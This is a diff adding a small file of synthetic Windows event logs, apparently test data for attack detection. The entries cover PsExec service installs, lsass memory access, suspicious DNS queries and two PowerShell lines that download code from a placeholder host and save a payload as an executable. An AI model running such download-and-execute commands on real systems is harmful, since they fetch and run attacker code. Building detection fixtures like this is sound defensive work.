@@ -1,0 +1,8 @@
+{"EventID":7045,"ServiceName":"PSEXESVC","Computer":"WS-014","Timestamp":"2026-08-20T10:01:11Z"}
+{"EventID":4104,"ScriptBlockText":"iex (New-Object Net.WebClient).DownloadString('http://bad.example/p.ps1')","Computer":"WS-022","Timestamp":"2026-08-20T10:03:44Z"}
+{"EventID":22,"QueryName":"aekwpqnckzmxobvrfhqtdlznm.example.com","Computer":"WS-031","Timestamp":"2026-08-20T10:06:10Z"}
+{"EventID":22,"QueryName":"exfilnode.onion","Computer":"WS-014","Timestamp":"2026-08-20T10:06:40Z"}
+{"EventID":10,"TargetImage":"C:\\Windows\\System32\\lsass.exe","GrantedAccess":"0x1fffff","Computer":"WS-022","Timestamp":"2026-08-20T10:09:12Z"}
+{"EventID":4104,"ScriptBlockText":"Invoke-WebRequest -Uri payload.bin -OutFile c:\\temp\\x.exe","Computer":"WS-031","Timestamp":"2026-08-20T10:11:02Z"}
+{"EventID":7045,"ServiceName":"PSEXESVC","Computer":"WS-031","Timestamp":"2026-08-20T10:12:55Z"}
+{"EventID":10,"TargetImage":"C:\\Windows\\System32\\lsass.exe","GrantedAccess":"0x1fffff","Computer":"WS-014","Timestamp":"2026-08-20T10:13:30Z"}
